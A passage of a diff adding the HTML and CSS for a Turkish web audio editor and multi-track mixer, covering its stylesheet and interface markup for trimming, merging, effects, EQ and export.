@@ -1,0 +1,1265 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SECOVVV Sound Studio Pro v4.2 — Profesyonel Web Ses Editörü & Çok Kanallı Mikser</title>
+    <script src="https://cdn.jsdelivr.net/npm/lamejs@1.2.1/lame.min.js" defer></script>
+    <style>
+        :root {
+            --bg-main: #070b12;
+            --bg-panel: #0c121d;
+            --bg-card: #111a28;
+            --bg-elev: #162235;
+            --border: rgba(0, 212, 255, 0.22);
+            --border-strong: rgba(0, 229, 255, 0.55);
+            --cyan: #00e5ff;
+            --cyan-dim: rgba(0, 229, 255, 0.14);
+            --green: #00e676;
+            --amber: #ffab40;
+            --red: #ff5252;
+            --purple: #b388ff;
+            --text: #e2f1ff;
+            --text-muted: #7f9bb8;
+            --mono: Consolas, "Cascadia Code", "Courier New", monospace;
+            --sans: "Segoe UI", system-ui, -apple-system, sans-serif;
+        }
+        * { box-sizing: border-box; }
+        html, body {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            background: var(--bg-main);
+            color: var(--text);
+            font-family: var(--sans);
+            user-select: none;
+        }
+
+        .app-shell {
+            display: grid;
+            grid-template-rows: 48px 40px 1fr 272px 28px;
+            width: 100vw;
+            height: 100vh;
+        }
+
+        /* 1. ÜST BAR */
+        .topbar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 14px;
+            background: linear-gradient(90deg, #0a1220, #0d1829, #0a1220);
+            border-bottom: 1px solid var(--border);
+            gap: 12px;
+        }
+        .brand {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-family: var(--mono);
+            font-weight: 700;
+            letter-spacing: 0.8px;
+            color: var(--cyan);
+            font-size: 14px;
+            white-space: nowrap;
+        }
+        .brand-badge {
+            padding: 2px 7px;
+            font-size: 10px;
+            border: 1px solid var(--cyan);
+            border-radius: 3px;
+            background: var(--cyan-dim);
+            color: #fff;
+        }
+        .fx-live-badge {
+            display: none;
+            padding: 2px 7px;
+            font-size: 10px;
+            border: 1px solid var(--amber);
+            border-radius: 3px;
+            background: rgba(255, 171, 64, 0.18);
+            color: var(--amber);
+            font-family: var(--mono);
+        }
+        .fx-live-badge.show { display: inline-block; }
+        .topbar-actions {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            flex-wrap: nowrap;
+            overflow-x: auto;
+        }
+
+        /* BUTONLAR */
+        .btn {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+            padding: 5px 10px;
+            border-radius: 4px;
+            border: 1px solid var(--border);
+            background: var(--bg-card);
+            color: var(--text);
+            font-family: var(--mono);
+            font-size: 11.2px;
+            cursor: pointer;
+            transition: background 0.12s, border-color 0.12s, transform 0.06s;
+            white-space: nowrap;
+        }
+        .btn:hover:not(:disabled) {
+            background: var(--bg-elev);
+            border-color: var(--border-strong);
+        }
+        .btn:active:not(:disabled) { transform: scale(0.97); }
+        .btn:disabled { opacity: 0.35; cursor: not-allowed; }
+        .btn-cyan {
+            background: rgba(0, 229, 255, 0.16);
+            border-color: var(--cyan);
+            color: #fff;
+            font-weight: 600;
+        }
+        .btn-cyan:hover:not(:disabled) { background: rgba(0, 229, 255, 0.28); }
+        .btn-green {
+            background: rgba(0, 230, 118, 0.16);
+            border-color: var(--green);
+            color: #c8ffd9;
+            font-weight: 600;
+        }
+        .btn-green:hover:not(:disabled) { background: rgba(0, 230, 118, 0.28); }
+        .btn-amber {
+            background: rgba(255, 171, 64, 0.16);
+            border-color: var(--amber);
+            color: #ffe4c4;
+            font-weight: 600;
+        }
+        .btn-amber:hover:not(:disabled) { background: rgba(255, 171, 64, 0.28); }
+        .btn-purple {
+            background: rgba(179, 136, 255, 0.16);
+            border-color: var(--purple);
+            color: #ede7ff;
+            font-weight: 600;
+        }
+        .btn-purple:hover:not(:disabled) { background: rgba(179, 136, 255, 0.28); }
+        .btn-red {
+            background: rgba(255, 82, 82, 0.16);
+            border-color: var(--red);
+            color: #ffd0d0;
+        }
+        .btn-red:hover:not(:disabled) { background: rgba(255, 82, 82, 0.30); }
+        .btn.active {
+            background: rgba(0, 230, 118, 0.24);
+            border-color: var(--green);
+            color: #fff;
+            box-shadow: 0 0 10px rgba(0, 230, 118, 0.22);
+        }
+        .btn.recording {
+            background: rgba(255, 23, 68, 0.38);
+            border-color: #ff1744;
+            color: #fff;
+            animation: pulseRec 1s infinite;
+        }
+        @keyframes pulseRec {
+            0%, 100% { box-shadow: 0 0 0 rgba(255, 23, 68, 0.6); }
+            50% { box-shadow: 0 0 14px rgba(255, 23, 68, 0.9); }
+        }
+
+        /* 2. HIZLI ARAÇ ÇUBUĞU (TEKRARSIZ) */
+        .toolbar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 12px;
+            background: var(--bg-panel);
+            border-bottom: 1px solid var(--border);
+            gap: 8px;
+            overflow-x: auto;
+        }
+        .tool-group {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            padding-right: 10px;
+            border-right: 1px solid rgba(255, 255, 255, 0.08);
+        }
+        .tool-group:last-child { border-right: none; padding-right: 0; }
+        .tool-btn { padding: 4px 8px; font-size: 10.8px; }
+
+        /* 3. ORTA ALAN: DALGA FORMU + SAĞ METRE PANELİ */
+        .workspace {
+            display: grid;
+            grid-template-columns: 1fr 224px;
+            min-height: 0;
+            background: #05080f;
+            position: relative;
+        }
+        .wave-container {
+            display: flex;
+            flex-direction: column;
+            min-width: 0;
+            min-height: 0;
+            position: relative;
+            border-right: 1px solid var(--border);
+        }
+        .ruler-bar {
+            height: 24px;
+            background: #0a101b;
+            border-bottom: 1px solid rgba(0, 212, 255, 0.2);
+            position: relative;
+            flex-shrink: 0;
+        }
+        #rulerCanvas {
+            width: 100%;
+            height: 100%;
+            display: block;
+            cursor: pointer;
+        }
+        .wave-stage {
+            flex: 1;
+            position: relative;
+            min-height: 0;
+            overflow: hidden;
+        }
+        #waveCanvas {
+            width: 100%;
+            height: 100%;
+            display: block;
+            cursor: crosshair;
+        }
+        .wave-scroll-bar {
+            height: 24px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 0 10px;
+            background: #090f19;
+            border-top: 1px solid rgba(0, 212, 255, 0.16);
+            font-family: var(--mono);
+            font-size: 10.8px;
+            color: var(--text-muted);
+            flex-shrink: 0;
+        }
+        .wave-scroll-bar input[type="range"] {
+            flex: 1;
+            accent-color: var(--cyan);
+            cursor: pointer;
+        }
+
+        /* DÜZELTİLDİ: inset: 0 ve overflow-y: auto ile buton kesilmesi tamamen giderildi */
+        .empty-state {
+            position: absolute;
+            inset: 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            background: radial-gradient(circle at center, rgba(0, 212, 255, 0.07), rgba(5, 8, 15, 0.92) 72%);
+            pointer-events: auto;
+            z-index: 5;
+            text-align: center;
+            padding: 12px 18px;
+            overflow-y: auto;
+        }
+        .empty-state.hidden { display: none; }
+        .empty-icon { font-size: 32px; color: var(--cyan); opacity: 0.9; line-height: 1; }
+        .empty-title { font-family: var(--mono); font-size: 14.5px; font-weight: 700; color: #fff; }
+        .empty-sub { font-size: 12px; color: var(--text-muted); max-width: 540px; line-height: 1.4; }
+        .empty-actions {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 4px;
+        }
+
+        /* SAĞ ANALİZ PANELİ */
+        .meter-panel {
+            display: flex;
+            flex-direction: column;
+            padding: 8px 10px;
+            gap: 7px;
+            background: var(--bg-panel);
+            overflow-y: auto;
+            min-height: 0;
+        }
+        .digital-clock {
+            background: #04080f;
+            border: 1px solid var(--border);
+            border-radius: 5px;
+            padding: 7px 8px;
+            text-align: center;
+            font-family: var(--mono);
+        }
+        .clock-main { font-size: 19px; font-weight: 700; color: var(--cyan); letter-spacing: 1px; }
+        .clock-sub { font-size: 10px; color: var(--text-muted); margin-top: 2px; }
+        .meter-box {
+            background: #04080f;
+            border: 1px solid var(--border);
+            border-radius: 5px;
+            padding: 6px;
+        }
+        .meter-label {
+            display: flex;
+            justify-content: space-between;
+            font-family: var(--mono);
+            font-size: 9.8px;
+            color: var(--text-muted);
+            margin-bottom: 4px;
+        }
+        #spectrumCanvas { width: 100%; height: 74px; display: block; border-radius: 3px; }
+        #vuCanvas { width: 100%; height: 30px; display: block; border-radius: 3px; }
+        .info-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 5px;
+            font-family: var(--mono);
+            font-size: 10.2px;
+        }
+        .info-chip {
+            background: var(--bg-card);
+            border: 1px solid rgba(255,255,255,0.06);
+            border-radius: 4px;
+            padding: 4px 6px;
+        }
+        .info-chip span { display: block; color: var(--text-muted); font-size: 9px; }
+        .info-chip strong { color: var(--text); }
+
+        /* 4. ALT PANEL */
+        .bottom-dock {
+            display: flex;
+            flex-direction: column;
+            background: var(--bg-panel);
+            border-top: 1px solid var(--border);
+            min-height: 0;
+        }
+        .dock-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 5px 12px;
+            background: #0a111d;
+            border-bottom: 1px solid rgba(0, 212, 255, 0.18);
+            gap: 8px;
+            flex-wrap: wrap;
+            flex-shrink: 0;
+        }
+        .transport-controls { display: flex; align-items: center; gap: 5px; }
+        .tab-bar { display: flex; gap: 3px; flex-wrap: wrap; }
+        .tab-btn {
+            padding: 4px 9px;
+            background: transparent;
+            border: 1px solid transparent;
+            border-radius: 4px;
+            color: var(--text-muted);
+            font-family: var(--mono);
+            font-size: 11px;
+            cursor: pointer;
+            transition: background 0.12s, color 0.12s;
+        }
+        .tab-btn:hover { color: #fff; background: rgba(255,255,255,0.05); }
+        .tab-btn.active {
+            color: var(--cyan);
+            border-color: var(--cyan);
+            background: var(--cyan-dim);
+            font-weight: 700;
+        }
+        .tab-badge {
+            display: inline-block;
+            margin-left: 4px;
+            padding: 0 5px;
+            border-radius: 8px;
+            background: var(--purple);
+            color: #0b0618;
+            font-size: 9.5px;
+            font-weight: 800;
+        }
+
+        .dock-content { flex: 1; overflow-y: auto; padding: 9px 14px; min-height: 0; }
+        .tab-pane { display: none; }
+        .tab-pane.active { display: grid; gap: 10px; }
+
+        .grid-trim { grid-template-columns: 1.25fr 1.15fr 1.1fr; }
+        .grid-merge { grid-template-columns: 1.15fr 1.2fr 0.9fr; }
+        .merge-seg-list {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 5px;
+            max-height: 54px;
+            overflow-y: auto;
+            padding-top: 2px;
+        }
+        .seg-chip {
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            padding: 3px 7px;
+            border-radius: 4px;
+            border: 1px solid rgba(0, 229, 255, 0.35);
+            background: #081220;
+            color: var(--text);
+            font-family: var(--mono);
+            font-size: 10px;
+            cursor: pointer;
+            max-width: 190px;
+            transition: background 0.12s, border-color 0.12s;
+        }
+        .seg-chip:hover { background: #0f2036; border-color: var(--cyan); }
+        .seg-chip.active { background: rgba(0, 229, 255, 0.2); border-color: var(--cyan); color: #fff; }
+        .seg-chip b { color: var(--amber); flex-shrink: 0; }
+        .seg-chip span { overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .grid-mixer { grid-template-columns: 1fr; }
+        .grid-dsp { grid-template-columns: repeat(4, minmax(175px, 1fr)); }
+        .grid-eq { grid-template-columns: 220px 1fr; }
+        .grid-export { grid-template-columns: repeat(3, minmax(200px, 1fr)); }
+
+        .card {
+            background: var(--bg-card);
+            border: 1px solid rgba(0, 212, 255, 0.16);
+            border-radius: 6px;
+            padding: 9px 11px;
+            display: flex;
+            flex-direction: column;
+            gap: 7px;
+        }
+        .card-title {
+            font-family: var(--mono);
+            font-size: 10.8px;
+            font-weight: 700;
+            color: var(--cyan);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 8px;
+        }
+        .slider-row {
+            display: flex;
+            flex-direction: column;
+            gap: 2px;
+            font-family: var(--mono);
+            font-size: 10.6px;
+        }
+        .slider-row label { display: flex; justify-content: space-between; color: var(--text-muted); }
+        .slider-row label b { color: var(--text); font-weight: 600; }
+        .slider-row input[type="range"] { width: 100%; accent-color: var(--cyan); cursor: pointer; }
+
+        .time-input-row {
+            display: grid;
+            grid-template-columns: 78px 1fr auto auto auto;
+            gap: 5px;
+            align-items: center;
+            font-family: var(--mono);
+            font-size: 11px;
+        }
+        .time-input-row input[type="text"] {
+            background: #070d17;
+            border: 1px solid var(--border);
+            color: #fff;
+            border-radius: 4px;
+            padding: 4px 6px;
+            font-family: var(--mono);
+            font-size: 11.8px;
+            font-weight: 700;
+            text-align: center;
+            outline: none;
+            width: 100%;
+        }
+        .time-input-row input[type="text"]:focus { border-color: var(--cyan); }
+        .nudge-btn { padding: 4px 7px; font-size: 10.4px; }
+
+        .action-grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 6px; }
+        .action-grid-3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 6px; }
+
+        select, input[type="number"], input[type="text"] {
+            background: #070d17;
+            border: 1px solid var(--border);
+            color: var(--text);
+            border-radius: 4px;
+            padding: 5px 7px;
+            font-family: var(--mono);
+            font-size: 11.2px;
+            outline: none;
+        }
+        select:focus, input[type="number"]:focus, input[type="text"]:focus { border-color: var(--cyan); }
+
+        .eq-bands {
+            display: grid;
+            grid-template-columns: repeat(5, 1fr);
+            gap: 10px;
+            align-items: center;
+        }
+        .eq-band {
+            background: #080f1a;
+            border: 1px solid rgba(255,255,255,0.06);
+            border-radius: 5px;
+            padding: 8px 6px;
+            text-align: center;
+            font-family: var(--mono);
+            font-size: 10.5px;
+        }
+        .eq-band .freq { color: var(--cyan); font-weight: 700; }
+        .eq-band .db { color: #fff; margin: 3px 0; }
+        .eq-band input[type="range"] { width: 100%; accent-color: var(--cyan); }
+
+        /* ÇOK KANALLI MİKSER (MULTI-TRACK) */
+        .mixer-toolbar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 8px;
+            padding-bottom: 6px;
+            border-bottom: 1px solid rgba(0, 212, 255, 0.14);
+        }
+        .mixer-tracks-list {
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+            max-height: 155px;
+            overflow-y: auto;
+            padding-right: 4px;
+        }
+        .mixer-track-row {
+            display: grid;
+            grid-template-columns: 185px 1.2fr 126px 110px auto;
+            align-items: center;
+            gap: 10px;
+            background: #09111d;
+            border: 1px solid rgba(0, 212, 255, 0.16);
+            border-radius: 5px;
+            padding: 6px 9px;
+            font-family: var(--mono);
+            font-size: 10.8px;
+        }
+        .mixer-track-row.main-track {
+            border-color: rgba(0, 229, 255, 0.42);
+            background: #0b1626;
+        }
+        .mixer-track-row.muted { opacity: 0.48; }
+        .mixer-track-row { cursor: pointer; transition: border-color .12s, box-shadow .12s, background .12s; }
+        .mixer-track-row:hover { border-color: rgba(0, 229, 255, 0.4); }
+        .mixer-track-row.selected { border-color: var(--cyan); background: #0c1a2c; box-shadow: inset 3px 0 0 var(--cyan), 0 0 0 1px rgba(0, 229, 255, 0.25); }
+        .trk-meter { height: 4px; background: #04080f; border-radius: 2px; overflow: hidden; margin-top: 2px; }
+        .trk-meter i { display: block; height: 100%; width: 100%; transform-origin: left center; transform: scaleX(0); will-change: transform; background: linear-gradient(90deg, #00e676 0%, #ffab40 80%, #ff5252 100%); }
+        #specSrcLabel { display: inline-block; max-width: 104px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; vertical-align: bottom; color: var(--cyan); }
+        .export-report { font-family: var(--mono); font-size: 10.2px; line-height: 1.5; color: var(--text-muted); background: #04080f; border: 1px solid rgba(0,212,255,.16); border-radius: 4px; padding: 6px 8px; }
+        .export-report b { color: var(--cyan); } .export-report .warn { color: #ff5252; }
+        .track-name-col {
+            min-width: 0;
+            display: flex;
+            flex-direction: column;
+            gap: 2px;
+        }
+        .track-name-col strong {
+            color: #fff;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+            font-size: 11px;
+        }
+        .track-name-col span {
+            color: var(--text-muted);
+            font-size: 9.8px;
+        }
+        .track-ctrl-group {
+            display: flex;
+            flex-direction: column;
+            gap: 2px;
+        }
+        .track-ctrl-group label {
+            display: flex;
+            justify-content: space-between;
+            font-size: 9.8px;
+            color: var(--text-muted);
+        }
+        .track-ctrl-group label b { color: var(--cyan); }
+        .track-ctrl-group input[type="range"] { width: 100%; accent-color: var(--cyan); margin: 0; }
+        .track-offset-box {
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+        .track-offset-box input[type="number"] {
+            width: 68px;
+            padding: 3px 5px;
+            font-size: 10.8px;
+            text-align: center;
+        }
+        .track-btns {
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+        .mini-btn {
+            padding: 3px 7px;
+            font-size: 10px;
+            min-width: 26px;
+        }
+        .mini-btn.mute-on {
+            background: rgba(255, 82, 82, 0.34);
+            border-color: var(--red);
+            color: #fff;
+        }
+        .mini-btn.solo-on {
+            background: rgba(255, 171, 64, 0.34);
+            border-color: var(--amber);
+            color: #fff;
+        }
+
+        /* 5. DURUM ÇUBUĞU */
+        .statusbar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 12px;
+            background: #050910;
+            border-top: 1px solid var(--border);
+            font-family: var(--mono);
+            font-size: 10.8px;
+            color: var(--text-muted);
+        }
+        .status-left { display: flex; align-items: center; gap: 14px; min-width: 0; }
+        .status-left span { white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+        .status-dot {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: var(--green);
+            display: inline-block;
+            margin-right: 5px;
+        }
+
+        #dropOverlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 229, 255, 0.14);
+            border: 3px dashed var(--cyan);
+            z-index: 90;
+            align-items: center;
+            justify-content: center;
+            font-family: var(--mono);
+            font-size: 20px;
+            font-weight: 700;
+            color: var(--cyan);
+            pointer-events: none;
+        }
+        #toast {
+            position: fixed;
+            bottom: 38px;
+            right: 16px;
+            padding: 8px 14px;
+            background: rgba(6, 18, 30, 0.96);
+            border: 1px solid var(--cyan);
+            border-radius: 5px;
+            font-family: var(--mono);
+            font-size: 11.4px;
+            color: #fff;
+            z-index: 100;
+            opacity: 0;
+            transform: translateY(8px);
+            pointer-events: none;
+            transition: opacity 0.2s, transform 0.2s;
+            box-shadow: 0 0 20px rgba(0, 229, 255, 0.25);
+        }
+        #toast.show { opacity: 1; transform: translateY(0); }
+
+        #progressOverlay, #dropChoiceModal {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(3, 7, 14, 0.78);
+            backdrop-filter: blur(4px);
+            z-index: 120;
+            align-items: center;
+            justify-content: center;
+        }
+        .modal-card {
+            width: min(410px, 92vw);
+            background: var(--bg-panel);
+            border: 1px solid var(--cyan);
+            border-radius: 8px;
+            padding: 18px;
+            font-family: var(--mono);
+            text-align: center;
+            box-shadow: 0 0 30px rgba(0, 229, 255, 0.18);
+        }
+        .progress-track {
+            width: 100%;
+            height: 10px;
+            background: #060c14;
+            border-radius: 5px;
+            overflow: hidden;
+            margin: 12px 0 6px;
+            border: 1px solid var(--border);
+        }
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, var(--cyan), var(--green));
+            transition: width 0.1s;
+        }
+        .drop-choice-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 8px;
+            margin: 14px 0 10px;
+        }
+
+        @media (max-width: 1150px) {
+            .workspace { grid-template-columns: 1fr 185px; }
+            .grid-trim, .grid-dsp { grid-template-columns: repeat(2, 1fr); }
+            .grid-eq, .grid-merge, .grid-export { grid-template-columns: 1fr; }
+            .mixer-track-row { grid-template-columns: 140px 1fr 110px 95px auto; gap: 6px; }
+        }
+        @media (max-width: 760px) {
+            .app-shell { grid-template-rows: 48px 40px 1fr 290px 26px; }
+            .workspace { grid-template-columns: 1fr; }
+            .meter-panel { display: none; }
+            .grid-trim { grid-template-columns: 1fr; }
+            .mixer-track-row { grid-template-columns: 1fr 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div id="dropOverlay">SES DOSYASINI BURAYA BIRAKIN (MP3, WAV, OGG, M4A, FLAC)</div>
+    <div id="toast"></div>
+
+    <div id="progressOverlay">
+        <div class="modal-card">
+            <div id="progressTitle" style="color:var(--cyan);font-weight:700;">İŞLENİYOR...</div>
+            <div class="progress-track"><div id="progressFill" class="progress-fill"></div></div>
+            <div id="progressText" style="font-size:11px;color:var(--text-muted);">%0</div>
+        </div>
+    </div>
+
+    <div id="dropChoiceModal">
+        <div class="modal-card">
+            <div style="color:var(--cyan);font-weight:700;font-size:13px;">BIRAKILAN DOSYA NASIL EKLENSİN?</div>
+            <div id="dropChoiceFileName" style="font-size:11px;color:var(--text-muted);margin-top:6px;"></div>
+            <div class="drop-choice-grid">
+                <button id="dcOpenNewBtn" class="btn btn-cyan" type="button">📂 Yeni Proje Aç</button>
+                <button id="dcAddLayerBtn" class="btn btn-purple" type="button">🎚 Miks Katmanı Ekle</button>
+                <button id="dcMergeStartBtn" class="btn btn-amber" type="button">⏮ Başa Birleştir</button>
+                <button id="dcMergeEndBtn" class="btn btn-green" type="button">⏭ Sona Birleştir</button>
+            </div>
+            <button id="dcCancelBtn" class="btn" type="button" style="width:100%;">İptal</button>
+        </div>
+    </div>
+
+    <input id="fileOpenInput" type="file" accept="audio/*,.mp3,.wav,.ogg,.m4a,.flac,.webm" style="display:none;">
+    <input id="fileMergeInput" type="file" accept="audio/*,.mp3,.wav,.ogg,.m4a,.flac,.webm" multiple style="display:none;">
+    <input id="fileLayerInput" type="file" accept="audio/*,.mp3,.wav,.ogg,.m4a,.flac,.webm" multiple style="display:none;">
+
+    <div class="app-shell">
+        
+        <header class="topbar">
+            <div class="brand">
+                <span>⚡ SECOVVV SOUND STUDIO</span>
+                <span class="brand-badge">PRO v4.2</span>
+                <span id="fxLiveBadge" class="fx-live-badge">CANLI DSP/EQ AKTİF</span>
+            </div>
+            <div class="topbar-actions">
+                <button id="openFileBtn" class="btn btn-cyan" type="button">📂 Ses Aç</button>
+                <button id="micRecordBtn" class="btn btn-red" type="button" title="Mikrofondan canlı ses kaydet">🎙 Mikrofon</button>
+                <button id="undoBtn" class="btn" type="button" disabled title="Geri Al (Ctrl+Z)">↶ Geri Al</button>
+                <button id="redoBtn" class="btn" type="button" disabled title="İleri Al (Ctrl+Y)">↷ İleri Al</button>
+                <button id="clearProjectBtn" class="btn" type="button" disabled title="Projeyi sıfırla">✖ Temizle</button>
+            </div>
+        </header>
+
+        
+        <div class="toolbar">
+            <div class="tool-group">
+                <button id="copyBtn" class="btn tool-btn" type="button" disabled title="Seçili aralığı kopyala (Ctrl+C)">📋 Kopyala</button>
+                <button id="pasteBtn" class="btn tool-btn" type="button" disabled title="İmleç noktasına yapıştır (Ctrl+V)">📌 Yapıştır</button>
+            </div>
+            <div class="tool-group">
+                <button id="fadeInBtn" class="btn tool-btn" type="button" disabled title="Seçili alana (veya başa 2sn) Fade-In uygula">📈 Fade In</button>
+                <button id="fadeOutBtn" class="btn tool-btn" type="button" disabled title="Seçili alana (veya sona 2sn) Fade-Out uygula">📉 Fade Out</button>
+                <button id="silenceBtn" class="btn tool-btn" type="button" disabled title="Seçili aralığı sessize al">🔇 Sessizleştir</button>
+                <button id="insertSilenceBtn" class="btn tool-btn" type="button" disabled title="İmleç noktasına 1 sn sessizlik ekle">⏸ +1sn Boşluk</button>
+            </div>
+            <div class="tool-group">
+                <button id="normalizeBtn" class="btn tool-btn btn-cyan" type="button" disabled title="Ses seviyesini -0.5 dB tepe noktasına optimize et">⚡ Normalize</button>
+                <button id="reverseBtn" class="btn tool-btn" type="button" disabled title="Seçili aralığı ters çevir">⇄ Ters Çevir</button>
+            </div>
+            <div class="tool-group">
+                <button id="selectAllBtn" class="btn tool-btn" type="button" disabled title="IN/OUT tutamaçlarını tüm parçaya sıfırla (Ctrl+A)">▣ Tümü</button>
+                <button id="zoomOutBtn" class="btn tool-btn" type="button" disabled title="Uzaklaş (-)">🔍−</button>
+                <button id="zoomInBtn" class="btn tool-btn" type="button" disabled title="Yakınlaş (+)">🔍+</button>
+                <button id="zoomFitBtn" class="btn tool-btn" type="button" disabled title="Ekrana Sığdır">⤢ Sığdır</button>
+            </div>
+        </div>
+
+        
+        <main class="workspace">
+            <div class="wave-container">
+                <div class="ruler-bar">
+                    <canvas id="rulerCanvas"></canvas>
+                </div>
+                <div class="wave-stage">
+                    <canvas id="waveCanvas"></canvas>
+                    <div id="emptyState" class="empty-state">
+                        <div class="empty-icon">✂🎛</div>
+                        <div class="empty-title">SES DOSYASI SÜRÜKLEYİP BIRAKIN VEYA AÇIN</div>
+                        <div class="empty-sub">Dalga formunun solundaki <b style="color:var(--green);">IN (Baş)</b> ve sağındaki <b style="color:var(--red);">OUT (Son)</b> tutamaçlarını sürükleyerek kesip kırpabilir; <b>Birleştir</b> ile başa/imlece/sona parça ekleyebilir veya <b>Çoklu Mikser</b> ile 2-3+ parçayı farklı ses seviyelerinde üst üste bindirebilirsiniz.</div>
+                        <div class="empty-actions">
+                            <button id="emptyOpenBtn" class="btn btn-cyan" type="button">📂 Bilgisayardan Ses Seç</button>
+                            <button id="emptyDemoBtn" class="btn" type="button">🎹 Demo Sinyal Üret</button>
+                        </div>
+                    </div>
+                </div>
+                <div class="wave-scroll-bar">
+                    <span id="zoomText">ZOOM: 1.0x</span>
+                    <input id="scrollSlider" type="range" min="0" max="0" step="0.001" value="0" disabled>
+                    <span id="selectionInfoText">ARALIK: —</span>
+                </div>
+            </div>
+
+            <aside class="meter-panel">
+                <div class="digital-clock">
+                    <div id="clockMain" class="clock-main">00:00.00</div>
+                    <div id="clockTotal" class="clock-sub">TOPLAM: 00:00.00</div>
+                </div>
+
+                <div class="meter-box">
+                    <div class="meter-label"><span>SPEKTRUM · <b id="specSrcLabel">MASTER</b></span><span>20Hz – 20kHz</span></div>
+                    <canvas id="spectrumCanvas"></canvas>
+                </div>
+
+                <div class="meter-box">
+                    <div class="meter-label"><span>STEREO PEAK / VU</span><span id="peakDbText">-∞ dB</span></div>
+                    <canvas id="vuCanvas"></canvas>
+                </div>
+
+                <div class="info-grid">
+                    <div class="info-chip"><span>ÖRNEKLEME</span><strong id="metaRate">—</strong></div>
+                    <div class="info-chip"><span>KANAL</span><strong id="metaCh">—</strong></div>
+                    <div class="info-chip"><span>GEÇMİŞ</span><strong id="metaHistory">0 / 0</strong></div>
+                    <div class="info-chip"><span>PANO</span><strong id="metaClip">Boş</strong></div>
+                </div>
+            </aside>
+        </main>
+
+        
+        <section class="bottom-dock">
+            <div class="dock-header">
+                <div class="transport-controls">
+                    <button id="goStartBtn" class="btn" type="button" disabled title="IN noktasına dön (Home)">⏮</button>
+                    <button id="playPauseBtn" class="btn btn-cyan" type="button" disabled title="Oynat / Duraklat (Space)">▶ Oynat</button>
+                    <button id="stopBtn" class="btn" type="button" disabled title="Durdur">⏹ Durdur</button>
+                    <button id="playSelBtn" class="btn btn-green" type="button" disabled title="Sadece IN–OUT arasını oynat (P)">▶ Aralığı Dinle</button>
+                    <button id="loopBtn" class="btn" type="button" disabled title="Döngü Modu (L)">🔁 Döngü: KAPALI</button>
+                </div>
+
+                <div class="tab-bar">
+                    <button class="tab-btn active" data-tab="trim" type="button">✂ Kes &amp; Kırp</button>
+                    <button class="tab-btn" data-tab="merge" type="button">🔗 Birleştir (Baş/Orta/Son)</button>
+                    <button class="tab-btn" data-tab="mixer" type="button">🎚 Çoklu Mikser <span id="mixerCountBadge" class="tab-badge" style="display:none;">0</span></button>
+                    <button class="tab-btn" data-tab="dsp" type="button">🎛 Efekt &amp; DSP</button>
+                    <button class="tab-btn" data-tab="eq" type="button">🎚 5-Bant EQ</button>
+                    <button class="tab-btn" data-tab="export" type="button">💾 Dışa Aktar</button>
+                </div>
+            </div>
+
+            <div class="dock-content">
+                
+                <div id="tab-trim" class="tab-pane grid-trim active">
+                    <div class="card">
+                        <div class="card-title">
+                            <span>HASSAS ARALIK (IN / OUT TUTAMAÇLARI)</span>
+                            <span id="trimDurBadge" style="color:var(--green);">Süre: 00:00.00</span>
+                        </div>
+                        <div class="time-input-row">
+                            <span style="color:var(--green);font-weight:700;">IN (Baş):</span>
+                            <input id="trimInInput" type="text" value="00:00.00" disabled title="Örn: 00:12.50 veya 12.5 yazıp Enter'a basın">
+                            <button id="inMinusBtn" class="btn nudge-btn" type="button" disabled title="-0.1 sn">−0.1</button>
+                            <button id="inPlusBtn" class="btn nudge-btn" type="button" disabled title="+0.1 sn">+0.1</button>
+                            <button id="setInAtPlayheadBtn" class="btn nudge-btn btn-green" type="button" disabled title="İmlecin olduğu yeri Başlangıç (IN) yap (Kısayol: I)">İmleç [I]</button>
+                        </div>
+                        <div class="time-input-row">
+                            <span style="color:var(--red);font-weight:700;">OUT (Son):</span>
+                            <input id="trimOutInput" type="text" value="00:00.00" disabled title="Örn: 01:05.20 veya 65.2 yazıp Enter'a basın">
+                            <button id="outMinusBtn" class="btn nudge-btn" type="button" disabled title="-0.1 sn">−0.1</button>
+                            <button id="outPlusBtn" class="btn nudge-btn" type="button" disabled title="+0.1 sn">+0.1</button>
+                            <button id="setOutAtPlayheadBtn" class="btn nudge-btn btn-red" type="button" disabled title="İmlecin olduğu yeri Bitiş (OUT) yap (Kısayol: O)">İmleç [O]</button>
+                        </div>
+                        <label style="display:flex;align-items:center;gap:7px;font-size:11px;color:var(--text-muted);cursor:pointer;margin-top:2px;">
